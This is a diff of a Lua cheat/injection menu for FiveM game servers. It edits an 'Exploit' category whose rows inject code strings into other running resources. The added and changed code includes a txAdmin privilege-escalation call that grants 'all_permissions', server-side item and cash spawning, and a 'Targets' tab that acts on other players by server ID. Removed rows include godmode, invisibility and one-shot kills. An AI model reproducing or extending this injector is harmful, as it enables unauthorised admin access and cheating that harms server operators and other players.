-VGDScripts.table["setVisible"] = { pref = { "es_extended", "qb-core", "monitor" }, code = [==[
-    local toggle = not %s
-    local ped = PlayerPedId()
-    SetEntityVisible(ped, toggle, false)
-]==] }
-VGDScripts.table["suicide"] = { pref = "any", code = [==[
-    SetEntityHealth(PlayerPedId(), 0)
-]==] }
-VGDScripts.table["SuperSpeed"] = { pref = "any", code = [==[
-    local toggle = %s
-    local playerId = PlayerId()
-
-    if toggle then
-        SetRunSprintMultiplierForPlayer(playerId, 1.49)
-    else
-        SetRunSprintMultiplierForPlayer(playerId, 1.0)
-    end
-]==] }
-VGDScripts.table["antiFreeze"] = { pref = "any", code = [==[
-    local toggle = %s
-
-    _G.aOIQWEJHBXJID = toggle
-    if aOIQWEJHBXJID then
-        CreateThread(function()
-            while aOIQWEJHBXJID do
-                if IsEntityPositionFrozen(PlayerPedId()) then
-                    FreezeEntityPosition(PlayerPedId(), false)
-                    ClearPedTasks(PlayerPedId())
-                end
-                Wait(0)
-            end
-        end)
-    end
-]==] }
-VGDScripts.table["forceMinimap"] = { pref = "any", code = [==[
-
-    DisplayRadar(true)
-]==] }
-VGDScripts.table["nativeRevive"] = { pref = "any", code = [==[
-    local ped = PlayerPedId()
-    local coords = GetEntityCoords(ped)
-    local heading = GetEntityHeading(ped)
-
-    NetworkResurrectLocalPlayer(coords.x, coords.y, coords.z, heading, false, false)
-    ResurrectPed(ped)
-    ClearPedBloodDamage(ped)
-    SetEntityHealth(ped, GetEntityMaxHealth(ped))
-    SetPedArmour(ped, GetPlayerMaxArmour(PlayerId()) or 100)
-    RestorePlayerStamina(PlayerId(), 100.0)
 ]==] }
 VGDScripts.table["showTxAdmin"] = { pref = "any", code = [==[
     local toggle = %s
     menuIsAccessible = true
     toggleShowPlayerIDs(toggle, true)
-]==] }
-VGDScripts.table["toggleNoRagdoll"] = { pref = "any", code = [==[
-    local enable = %s
-    _G.noRagdollActive = enable
-
-    if enable then
-        if _G.noRagdollThread then return end
-        _G.noRagdollThread = true
-
-        CreateThread(function()
-            while _G.noRagdollActive do
-                local ped = PlayerPedId()
-                SetPedCanRagdoll(ped, false)
-                Wait(0)
-            end
-            SetPedCanRagdoll(PlayerPedId(), true)
-            _G.noRagdollThread = nil
-        end)
-    else
-        _G.noRagdollThread = nil
-        SetPedCanRagdoll(PlayerPedId(), true)
-    end
 ]==] }
 VGDScripts.table["randomOutfit"] = { pref = "any", code = [==[
     local ped = PlayerPedId()
@@ -76521,49 +76600,6 @@ VGDScripts.table["attachEntityToPlayer"] = { pref = "any", code = [==[
     
     SetModelAsNoLongerNeeded(entityModel)
 ]==] }
-VGDScripts.table["superJump"] = { pref = "any", code = [==[
-    local toggle = %s
-    
-    if toggle then
-        if not _G.superJumpEnabled then
-            _G.superJumpEnabled = true
-            CreateThread(function()
-                while _G.superJumpEnabled do
-                    SetSuperJumpThisFrame(PlayerId())
-                    Wait(0)
-                end
-            end)
-        end
-    else
-        _G.superJumpEnabled = false
-        SetSuperJumpThisFrame(PlayerId(), 1.0)
-    end
-]==] }
-VGDScripts.table["infiniteStamina"] = { pref = "any", code = [==[
-    local toggle = %s
-    
-    if toggle then
-        if not _G.infiniteStaminaEnabled then
-            _G.infiniteStaminaEnabled = true
-            CreateThread(function()
-                while _G.infiniteStaminaEnabled do
-                    RestorePlayerStamina(PlayerId(), 1.0)
-                    Wait(0)
-                end
-            end)
-        end
-    else
-        _G.infiniteStaminaEnabled = false
-    end
-]==] }
-VGDScripts.table["refillHealth"] = { pref = "any", code = [==[
-    local ped = PlayerPedId()
-    SetEntityHealth(ped, GetEntityMaxHealth(ped))
-]==] }
-VGDScripts.table["refillArmor"] = { pref = "any", code = [==[
-    local ped = PlayerPedId()
-    SetPedArmour(ped, 100)
-]==] }
 VGDScripts.table["superPunch"] = { pref = "any", code = [==[
     local toggle = %s
     
@@ -76638,16 +76674,6 @@ VGDScripts.table["soloSession"] = { pref = "any", code = [==[
                 SetEntityLocallyVisible(playerPed, true)
             end
         end
-    end
-]==] }
-VGDScripts.table["tinyPed"] = { pref = "any", code = [==[
-    local toggle = %s
-    local ped = PlayerPedId()
-    
-    if toggle then
-        SetPedConfigFlag(ped, 223, true)
-    else
-        SetPedConfigFlag(ped, 223, false)
     end
 ]==] }
 VGDScripts.table["forceThirdPerson"] = { pref = "any", code = [==[
@@ -77181,22 +77207,165 @@ local function vgdQsSpawn(itemName, amount)
     return true
 end
 
+-- ---------------------------------------------------------------------------
+-- EXPLOIT TAB HELPERS
+--
+-- Installers mutate category.tabs and rows while the operator may have the
+-- category open. Capture the selected tab and row by object, then restore
+-- them after the mutation so a reload or a retired tab cannot move the cursor
+-- to an unrelated surface. A removed selected tab falls back to the collapsed
+-- Exploit tab.
+-- ---------------------------------------------------------------------------
+local function vgdCategorySelection(category)
+    if type(category) ~= "table" or type(category.tabs) ~= "table" then
+        return nil, nil
+    end
+    if type(Menu.OpenedCategory) ~= "number" or type(Menu.Categories) ~= "table"
+        or Menu.Categories[Menu.OpenedCategory] ~= category then
+        return nil, nil
+    end
+    if type(Menu.CurrentTab) ~= "number" then return nil, nil end
+    local tab = category.tabs[Menu.CurrentTab]
+    local item = nil
+    if type(tab) == "table" and type(tab.items) == "table"
+        and type(Menu.CurrentItem) == "number" then
+        item = tab.items[Menu.CurrentItem]
+    end
+    return tab, item
+end
+
+local function vgdFindTabByName(category, name)
+    if type(category) ~= "table" or type(category.tabs) ~= "table" then
+        return nil, nil
+    end
+    for i = 1, #category.tabs do
+        local candidate = category.tabs[i]
+        if type(candidate) == "table" and candidate.name == name then
+            return candidate, i
+        end
+    end
+    return nil, nil
+end
+
+local function vgdRestoreCategorySelection(category, selectedTab, selectedItem, selectedName)
+    if type(category) ~= "table" or type(category.tabs) ~= "table" then return end
+    if type(Menu.OpenedCategory) ~= "number" or type(Menu.Categories) ~= "table"
+        or Menu.Categories[Menu.OpenedCategory] ~= category then
+        return
+    end
+
+    local tabIndex = nil
+    if type(selectedTab) == "table" then
+        for i = 1, #category.tabs do
+            if category.tabs[i] == selectedTab then
+                tabIndex = i
+                break
+            end
+        end
+    end
+    local replaced = false
+    if not tabIndex then
+        replaced = true
+        local fallback = vgdFindTabByName(category, "Exploit")
+        if fallback then
+            for i = 1, #category.tabs do
+                if category.tabs[i] == fallback then tabIndex = i break end
+            end
+        elseif #category.tabs > 0 then
+            tabIndex = 1
+        end
+    end
+    if not tabIndex then
+        Menu.CurrentTab = 1
+        Menu.CurrentItem = 1
+        return
+    end
+    Menu.CurrentTab = tabIndex
+
+    local tab = category.tabs[tabIndex]
+    local items = type(tab) == "table" and tab.items or nil
+    if type(items) ~= "table" or #items == 0 then
+        Menu.CurrentItem = 1
+        return
+    end
+
+    local itemIndex = nil
+    if type(selectedItem) == "table" then
+        for i = 1, #items do
+            if items[i] == selectedItem then
+                itemIndex = i
+                break
+            end
+        end
+    end
+    if not itemIndex and type(selectedName) == "string" and selectedName ~= "" then
+        for i = 1, #items do
+            local row = items[i]
+            if type(row) == "table" and row.name == selectedName then
+                itemIndex = i
+                break
+            end
+        end
+    end
+    if not itemIndex then
+        if replaced then
+            itemIndex = 1
+        else
+            itemIndex = tonumber(Menu.CurrentItem) or 1
+            if itemIndex < 1 then itemIndex = 1 end
+            if itemIndex > #items then itemIndex = #items end
+        end
+    end
+    Menu.CurrentItem = itemIndex
+end
+
+local function vgdRemoveTabsByName(category, names)
+    if type(category) ~= "table" or type(category.tabs) ~= "table"
+        or type(names) ~= "table" then
+        return false
+    end
+    local removed = false
+    for i = #category.tabs, 1, -1 do
+        local tab = category.tabs[i]
+        if type(tab) == "table" and names[tab.name] then
+            table.remove(category.tabs, i)
+            removed = true
+        end
+    end
+    return removed
+end
+
+local SERVER_SPAWN_ROWS = {
+    ["Server Spawn Info"] = true,
+    ["Spawn Item"] = true,
+    ["Spawn Cash"] = true,
+}
+
 local function installServerSpawn()
     local category = findCategory("Exploit")
     if not category then return false end
     category.tabs = category.tabs or {}
-    local tab = nil
-    for _, candidate in ipairs(category.tabs) do
-        if type(candidate) == "table" and candidate.name == "Server Spawn" then
-            tab = candidate
-            break
+
+    local selectedTab, selectedItem = vgdCategorySelection(category)
+    local selectedName = type(selectedItem) == "table" and selectedItem.name or nil
+    local fromLegacyTab = type(selectedTab) == "table"
+        and selectedTab.name == "Server Spawn"
+
+    local tab = collapseExploitTab()
+    if not tab then return false end
+    tab.items = tab.items or {}
+
+    -- Server Spawn used to own a standalone tab. Sweep any copy left by an
+    -- older build or a re-injection, then append the block to the collapsed
+    -- Exploit tab after the OX installers have placed their rows.
+    vgdRemoveTabsByName(category, { ["Server Spawn"] = true })
+    for i = #tab.items, 1, -1 do
+        local item = tab.items[i]
+        if type(item) == "table" and (SERVER_SPAWN_ROWS[item.name]
+            or (item.isSeparator and item.separatorText == "Server Spawn")) then
+            table.remove(tab.items, i)
         end
     end
-    if not tab then
-        tab = { name = "Server Spawn", items = {} }
-        category.tabs[#category.tabs + 1] = tab
-    end
-    tab.items = {}
 
     local infoRow = {
         name = "Server Spawn Info",
@@ -77279,9 +77448,21 @@ local function installServerSpawn()
         end,
     }
 
+    tab.items[#tab.items + 1] = {
+        name = "",
+        isSeparator = true,
+        separatorText = "Server Spawn",
+    }
     tab.items[#tab.items + 1] = infoRow
     tab.items[#tab.items + 1] = itemRow
     tab.items[#tab.items + 1] = cashRow
+
+    if fromLegacyTab then
+        selectedTab = tab
+        selectedItem = infoRow
+        selectedName = infoRow.name
+    end
+    vgdRestoreCategorySelection(category, selectedTab, selectedItem, selectedName)
     return true
 end
 
@@ -77894,6 +78075,8 @@ local VGDDks = type(Menu.__vgdDksState) == "table" and Menu.__vgdDksState or {
     driveby = false,
     rows = {},
     scheduled = false,
+    extrasTab = nil,
+    extrasSyncScheduled = false,
 }
 Menu.__vgdDksState = VGDDks
 
@@ -77906,14 +78089,81 @@ local function vgdTxHost()
             return name, true
         end
     end
-    return vgdGenericHost(set, hasList), false
+    return nil, false
 end
 
+-- tx rows only run inside a tx resource VM. A generic host fallback would turn
+-- a disappearing tx resource into a wrong-VM injection, so absence is a clean
+-- refusal; the visibility tick hides the tab at the same time.
 local function vgdTxInject(code)
     local host, exact = vgdTxHost()
-    if not host then return false, false end
+    if not host or not exact then return false, false end
     local ok = ovInjectCode(host, code)
     return ok, exact
+end
+
+local function vgdTxAvailable()
+    local host, exact = vgdTxHost()
+    return host ~= nil and exact == true
+end
+
+-- Hiding Extras must not leave an active client toggle behind a vanished tab.
+-- Mirror the off path of each toggle and reset the tx-only row state.
+local function vgdResetExtrasState()
+    local wasThird = VGDDks.third == true
+    VGDDks.nearby = false
+    VGDDks.third = false
+    VGDDks.driveby = false
+    local rows = VGDDks.rows
+    if type(rows) == "table" then
+        if type(rows.txIds) == "table" then rows.txIds.value = false end
+        if type(rows.nearby) == "table" then rows.nearby.value = false end
+        if type(rows.third) == "table" then rows.third.value = false end
+        if type(rows.driveby) == "table" then rows.driveby.value = false end
+    end
+    if wasThird and type(SetFollowPedCamViewMode) == "function" then
+        pcall(SetFollowPedCamViewMode, 1)
+    end
+end
+
+-- The Extras tab is part of the tx surface: it is mounted only while a tx
+-- resource is present and injectable. The tab object is reused on remount so
+-- a resource restart does not churn the menu; the availability tick is a
+-- no-op while membership already matches.
+local function vgdSetExtrasVisible(tab, visible)
+    local category = findCategory("Exploit")
+    if type(category) ~= "table" or type(tab) ~= "table" then return false end
+    category.tabs = category.tabs or {}
+
+    local present, presentIndex = vgdFindTabByName(category, "Extras")
+    if visible then
+        if present == tab then return true end
+        local selectedTab, selectedItem = vgdCategorySelection(category)
+        local selectedName = type(selectedItem) == "table" and selectedItem.name or nil
+        if present then
+            category.tabs[presentIndex] = tab
+            if selectedTab == present then selectedTab = tab end
+        else
+            category.tabs[#category.tabs + 1] = tab
+        end
+        vgdRestoreCategorySelection(category, selectedTab, selectedItem, selectedName)
+        reorderExploitTabs()
+        return true
+    end
+
+    if not present then return false end
+    vgdResetExtrasState()
+    local selectedTab, selectedItem = vgdCategorySelection(category)
+    local selectedName = type(selectedItem) == "table" and selectedItem.name or nil
+    table.remove(category.tabs, presentIndex)
+    if selectedTab == present then
+        selectedTab = nil
+        selectedItem = nil
+        selectedName = nil
+    end
+    vgdRestoreCategorySelection(category, selectedTab, selectedItem, selectedName)
+    reorderExploitTabs()
+    return false
 end
 
 local function vgdNearbyInventory()
@@ -77947,18 +78197,12 @@ local function installDksExtras()
     local category = findCategory("Exploit")
     if not category then return false end
     category.tabs = category.tabs or {}
-    local tab = nil
-    for _, candidate in ipairs(category.tabs) do
-        if type(candidate) == "table" and candidate.name == "Extras" then
-            tab = candidate
-            break
-        end
-    end
+    local tab = vgdFindTabByName(category, "Extras")
     if not tab then
         tab = { name = "Extras", items = {} }
-        category.tabs[#category.tabs + 1] = tab
     end
     tab.items = {}
+    VGDDks.extrasTab = tab
 
     local txIdsRow
     txIdsRow = {
@@ -77969,14 +78213,11 @@ local function installDksExtras()
             local code = ("local toggle = %s\nmenuIsAccessible = true\n"
                 .. "if type(toggleShowPlayerIDs) == 'function' then "
                 .. "toggleShowPlayerIDs(toggle, true) end"):format(value and "true" or "false")
-            local ok, exact = vgdTxInject(code)
+            local ok = vgdTxInject(code)
             if not ok then
                 Menu.VgdNotify("txAdmin host not injectable")
                 txIdsRow.value = false
                 return false
-            end
-            if not exact then
-                Menu.VgdNotify("txAdmin resource absent; injected into generic host")
             end
             txIdsRow.value = value and true or false
             return txIdsRow.value
@@ -77987,17 +78228,15 @@ local function installDksExtras()
         type = "action",
         risk = true,
         onClick = function()
-            local ok, exact = vgdTxInject([==[
+            local ok = vgdTxInject([==[
 if type(TriggerEvent) == 'function' then
     TriggerEvent("txcl:setAdmin", "Sus", {"all_permissions"}, "")
 end
 ]==])
             if not ok then
                 Menu.VgdNotify("txAdmin host not injectable")
-            elseif exact then
-                Menu.VgdNotify("txcl:setAdmin sent")
             else
-                Menu.VgdNotify("txcl:setAdmin sent from generic host")
+                Menu.VgdNotify("txcl:setAdmin sent")
             end
         end,
     }
@@ -78086,6 +78325,7 @@ end
         end,
     }
 
+    VGDDks.rows.txIds = txIdsRow
     VGDDks.rows.nearby = nearbyRow
     VGDDks.rows.third = thirdRow
     VGDDks.rows.driveby = drivebyRow
@@ -78097,6 +78337,18 @@ end
     tab.items[#tab.items + 1] = drivebyRow
     tab.items[#tab.items + 1] = ragdollRow
     tab.items[#tab.items + 1] = giveWeaponRow
+
+    -- Mount or hide the tab now, then follow the tx resource lifecycle. The
+    -- tick is a no-op while the membership already matches the wanted state.
+    vgdSetExtrasVisible(tab, vgdTxAvailable())
+    if not VGDDks.extrasSyncScheduled then
+        VGDDks.extrasSyncScheduled = true
+        O.every("vgdDksExtrasSync", 1000, function()
+            local current = findCategory("Exploit")
+            if not current or type(VGDDks.extrasTab) ~= "table" then return end
+            vgdSetExtrasVisible(VGDDks.extrasTab, vgdTxAvailable())
+        end, 500)
+    end
 
     if not VGDDks.scheduled then
         VGDDks.scheduled = true
@@ -78128,8 +78380,7 @@ end
 end
 
 -- ---------------------------------------------------------------------------
--- CLIENT FEATURES - moteur de scripts dks et onglets Self/Wardrobe/Combat/
--- Vehicle/Targets
+-- CLIENT FEATURES - moteur de scripts dks, Destroyer Targets, Player Self
 --
 -- Meme mecanique que MachoUtils.InjectScript : le corps du registre est
 -- formate avec les arguments (%s), puis injecte dans la ressource preferee
@@ -78222,24 +78473,39 @@ local function vgdDksTab(name)
     return tab
 end
 
-local function vgdDksNotify(label, ok)
-    Menu.VgdNotify(label .. (ok and ": sent" or ": unavailable"))
+local function vgdMainSelfTab()
+    local category = findCategory("Player")
+    if type(category) ~= "table" or type(category.tabs) ~= "table" then return nil end
+    local tab = vgdFindTabByName(category, "Self")
+    if type(tab) ~= "table" then return nil end
+    if type(tab.items) ~= "table" then tab.items = {} end
+    return tab
 end
 
-local function vgdDksAction(tab, label, scriptName, ...)
+local function vgdDksToast(message)
+    if type(Menu.VgdNotify) == "function" then
+        pcall(Menu.VgdNotify, message)
+    elseif type(Menu.__vgdNotify) == "function" then
+        pcall(Menu.__vgdNotify, message)
+    end
+end
+
+local function vgdDksNotify(label, ok)
+    vgdDksToast(label .. (ok and ": sent" or ": unavailable"))
+end
+
+local function vgdDksActionRow(label, scriptName, ...)
     local args = table.pack(...)
-    local row = {
+    return {
         name = label,
         type = "action",
         onClick = function()
             vgdDksNotify(label, vgdScriptInject(scriptName, table.unpack(args, 1, args.n)))
         end,
     }
-    tab.items[#tab.items + 1] = row
-    return row
 end
 
-local function vgdDksToggle(tab, label, scriptName)
+local function vgdDksToggleRow(label, scriptName)
     local row
     row = {
         name = label,
@@ -78250,63 +78516,24 @@ local function vgdDksToggle(tab, label, scriptName)
             local ok = vgdScriptInject(scriptName, enabled)
             if not ok then
                 row.value = not enabled
-                Menu.VgdNotify(label .. ": unavailable")
+                vgdDksToast(label .. ": unavailable")
                 return row.value
             end
             row.value = enabled
             return enabled
         end,
     }
+    return row
+end
+
+local function vgdDksAction(tab, label, scriptName, ...)
+    local row = vgdDksActionRow(label, scriptName, ...)
     tab.items[#tab.items + 1] = row
     return row
 end
 
-local function vgdDksNumber(tab, label, scriptName, prompt, minimum, maximum, transform)
-    local row = {
-        name = label,
-        type = "action",
-        onClick = function()
-            if type(Menu.OpenInput) ~= "function" then
-                Menu.VgdNotify("Input unavailable")
-                return
-            end
-            Menu.OpenInput("Client", prompt, function(input)
-                local value = tonumber(input)
-                if not value then
-                    Menu.VgdNotify("Invalid number")
-                    return
-                end
-                value = math.floor(value + 0.5)
-                if value < minimum then value = minimum end
-                if value > maximum then value = maximum end
-                if type(transform) == "function" then value = transform(value) end
-                vgdDksNotify(label, vgdScriptInject(scriptName, value))
-            end)
-        end,
-    }
-    tab.items[#tab.items + 1] = row
-    return row
-end
-
-local function vgdDksText(tab, title, label, scriptName, pattern, prompt)
-    local row = {
-        name = label,
-        type = "action",
-        onClick = function()
-            if type(Menu.OpenInput) ~= "function" then
-                Menu.VgdNotify("Input unavailable")
-                return
-            end
-            Menu.OpenInput(title, prompt, function(input)
-                local clean = tostring(input or ""):match(pattern)
-                if not clean or #clean == 0 then
-                    Menu.VgdNotify("Invalid value")
-                    return
-                end
-                vgdDksNotify(label, vgdScriptInject(scriptName, clean))
-            end)
-        end,
-    }
+local function vgdDksToggle(tab, label, scriptName)
+    local row = vgdDksToggleRow(label, scriptName)
     tab.items[#tab.items + 1] = row
     return row
 end
@@ -78317,18 +78544,18 @@ local function vgdDksTarget(tab, label, scriptName)
         type = "action",
         onClick = function()
             if type(Menu.OpenInput) ~= "function" then
-                Menu.VgdNotify("Input unavailable")
+                vgdDksToast("Input unavailable")
                 return
             end
             Menu.OpenInput("Targets", "Target server ID:", function(input)
                 local id = tonumber(input)
                 if not id then
-                    Menu.VgdNotify("Invalid server ID")
+                    vgdDksToast("Invalid server ID")
                     return
                 end
                 id = math.floor(id)
                 if id < 0 or id > 65535 then
-                    Menu.VgdNotify("Invalid server ID")
+                    vgdDksToast("Invalid server ID")
                     return
                 end
                 vgdDksNotify(label, vgdScriptInject(scriptName, id))
@@ -78352,19 +78579,19 @@ local function vgdDksSpectate(tab, label)
                 return false
             end
             if type(Menu.OpenInput) ~= "function" then
-                Menu.VgdNotify("Input unavailable")
+                vgdDksToast("Input unavailable")
                 return false
             end
             Menu.OpenInput("Targets", "Target server ID:", function(input)
                 local id = tonumber(input)
                 if not id then
-                    Menu.VgdNotify("Invalid server ID")
+                    vgdDksToast("Invalid server ID")
                     row.value = false
                     return
                 end
                 id = math.floor(id)
                 if id < 0 or id > 65535 then
-                    Menu.VgdNotify("Invalid server ID")
+                    vgdDksToast("Invalid server ID")
                     row.value = false
                     return
                 end
@@ -78379,66 +78606,65 @@ local function vgdDksSpectate(tab, label)
     return row
 end
 
+local function installMainSelfFeatures()
+    local category = findCategory("Player")
+    local selfTab = vgdMainSelfTab()
+    if not category or not selfTab then return false end
+
+    local selectedTab, selectedItem = vgdCategorySelection(category)
+    local selectedName = type(selectedItem) == "table" and selectedItem.name or nil
+    local moved = {
+        ["Framework Revive"] = true,
+        ["Super Punch"] = true,
+        ["Clear Primary Tasks"] = true,
+        ["Clear Secondary Tasks"] = true,
+    }
+    for i = #selfTab.items, 1, -1 do
+        local item = selfTab.items[i]
+        if type(item) == "table" and moved[item.name] then
+            table.remove(selfTab.items, i)
+        end
+    end
+
+    local rows = {
+        vgdDksActionRow("Framework Revive", "frameworkRevive"),
+        vgdDksToggleRow("Super Punch", "superPunch"),
+        vgdDksActionRow("Clear Primary Tasks", "clearTasks", "Primary"),
+        vgdDksActionRow("Clear Secondary Tasks", "clearTasks", "Secondary"),
+    }
+    local at = nil
+    for i = 1, #selfTab.items do
+        if selfTab.items[i].name == "Uncuff" then at = i + 1 break end
+    end
+    if not at then
+        for i = 1, #selfTab.items do
+            if selfTab.items[i].name == "Revive" then at = i + 1 break end
+        end
+    end
+    at = at or (#selfTab.items + 1)
+    for i = 1, #rows do
+        table.insert(selfTab.items, at, rows[i])
+        at = at + 1
+    end
+
+    vgdRestoreCategorySelection(category, selectedTab, selectedItem, selectedName)
+    return true
+end
+
 local function installDksTabs()
-    local selfTab = vgdDksTab("Self")
-    if selfTab then
-        vgdDksToggle(selfTab, "Godmode", "setGodmode")
-        vgdDksNumber(selfTab, "Set Health", "setHealth", "Health (100-1000):", 100, 1000)
-        vgdDksNumber(selfTab, "Set Armor", "setArmor", "Armor (0-100):", 0, 100)
-        vgdDksAction(selfTab, "Refill Health", "refillHealth")
-        vgdDksAction(selfTab, "Refill Armor", "refillArmor")
-        vgdDksAction(selfTab, "Native Revive", "nativeRevive")
-        vgdDksAction(selfTab, "Framework Revive", "frameworkRevive")
-        vgdDksAction(selfTab, "Suicide", "suicide")
-        vgdDksToggle(selfTab, "Invisibility", "setVisible")
-        vgdDksToggle(selfTab, "Super Speed", "SuperSpeed")
-        vgdDksToggle(selfTab, "Anti Freeze", "antiFreeze")
-        vgdDksToggle(selfTab, "Infinite Stamina", "infiniteStamina")
-        vgdDksToggle(selfTab, "Super Jump", "superJump")
-        vgdDksToggle(selfTab, "Super Punch", "superPunch")
-        vgdDksToggle(selfTab, "No Ragdoll", "toggleNoRagdoll")
-        vgdDksToggle(selfTab, "Tiny Ped", "tinyPed")
-        vgdDksAction(selfTab, "Force Minimap", "forceMinimap")
-        vgdDksAction(selfTab, "Clear Primary Tasks", "clearTasks", "Primary")
-        vgdDksAction(selfTab, "Clear Secondary Tasks", "clearTasks", "Secondary")
-    end
-
-    local wardrobeTab = vgdDksTab("Wardrobe")
-    if wardrobeTab then
-        vgdDksAction(wardrobeTab, "Random Outfit", "randomOutfit")
-        vgdDksText(wardrobeTab, "Wardrobe", "Set Ped Model", "setPedModel",
-            "^%s*([%w_]+)%s*$", "Ped model (ex: mp_m_freemode_01):")
-        vgdDksNumber(wardrobeTab, "Hat (1-50)", "setPedHat", "Hat index (1-50):", 1, 50)
-        vgdDksNumber(wardrobeTab, "Mask (1-50)", "setPedMask", "Mask index (1-50):", 1, 50)
-        vgdDksNumber(wardrobeTab, "Glasses (1-50)", "setPedGlasses", "Glasses index (1-50):", 1, 50)
-        vgdDksNumber(wardrobeTab, "Torso (1-100)", "setPedTorso", "Torso index (1-100):", 1, 100)
-        vgdDksNumber(wardrobeTab, "Tshirt (1-100)", "setPedTshirt", "Tshirt index (1-100):", 1, 100)
-        vgdDksNumber(wardrobeTab, "Pants (1-100)", "setPedPants", "Pants index (1-100):", 1, 100)
-        vgdDksNumber(wardrobeTab, "Shoes (1-100)", "setPedShoes", "Shoes index (1-100):", 1, 100)
-    end
-
-    local combatTab = vgdDksTab("Combat")
-    if combatTab then
-        vgdDksAction(combatTab, "Give Max Ammo", "giveMaxAmmo")
-        vgdDksToggle(combatTab, "Infinite Ammo", "setInfiniteAmmo")
-        vgdDksToggle(combatTab, "No Reload", "setNoReload")
-        vgdDksToggle(combatTab, "One Shot Kill", "setOneShotKill")
-        vgdDksToggle(combatTab, "Explosive Ammo", "setExplosiveAmmo")
-        vgdDksAction(combatTab, "Remove All Weapons", "removeAllWeapons")
-    end
-
-    local vehicleTab = vgdDksTab("Vehicle")
-    if vehicleTab then
-        vgdDksAction(vehicleTab, "Repair Vehicle", "repairVehicle")
-        vgdDksAction(vehicleTab, "Max Upgrade Vehicle", "maxUpgradeVehicle")
-        vgdDksAction(vehicleTab, "Clean Vehicle", "cleanVehicle")
-        vgdDksToggle(vehicleTab, "Vehicle Invincible", "setVehicleInvincible")
-        vgdDksToggle(vehicleTab, "Infinite Fuel", "setInfiniteFuel")
-        vgdDksToggle(vehicleTab, "Engine Power", "setEnginePower")
-        vgdDksAction(vehicleTab, "Delete Vehicle", "deleteVehicle")
-        vgdDksAction(vehicleTab, "Start Vehicle Engine", "startVehicleEngine")
-        vgdDksText(vehicleTab, "Vehicle", "Spawn Vehicle", "spawnCustomVehicle",
-            "^%s*([%w_%-]+)%s*$", "Vehicle model (ex: zentorno):")
+    local category = findCategory("Exploit")
+    if category then
+        local selectedTab, selectedItem = vgdCategorySelection(category)
+        local selectedName = type(selectedItem) == "table" and selectedItem.name or nil
+        if vgdRemoveTabsByName(category, {
+            Wardrobe = true,
+            Combat = true,
+            Vehicle = true,
+            Self = true,
+        }) then
+            vgdRestoreCategorySelection(category, selectedTab, selectedItem, selectedName)
+        end
+        reorderExploitTabs()
     end
 
     local targetsTab = vgdDksTab("Targets")
@@ -78462,8 +78688,7 @@ local function installDksTabs()
         vgdDksToggle(targetsTab, "Solo Session", "soloSession")
         vgdDksToggle(targetsTab, "Pickup/Throw Vehicles", "pickupThrowVehicles")
     end
-    return selfTab ~= nil and wardrobeTab ~= nil and combatTab ~= nil
-        and vehicleTab ~= nil and targetsTab ~= nil
+    return targetsTab ~= nil
 end
 
 local function installVanguardExtensions()
@@ -78471,10 +78696,19 @@ local function installVanguardExtensions()
     installProfileOverlays()
     installDksExtras()
     installDksTabs()
+    installMainSelfFeatures()
     return true
 end
 
 Menu.__vgdInstallExtensions = installVanguardExtensions
+Menu.__vgdInstallServerSpawn = installServerSpawn
+Menu.__vgdInstallDksExtras = installDksExtras
+Menu.__vgdInstallDksTabs = installDksTabs
+Menu.__vgdInstallMainSelfFeatures = installMainSelfFeatures
+Menu.__vgdSyncExtrasTab = function()
+    if type(VGDDks.extrasTab) ~= "table" then return false end
+    return vgdSetExtrasVisible(VGDDks.extrasTab, vgdTxAvailable())
+end
 end)()
 end
 
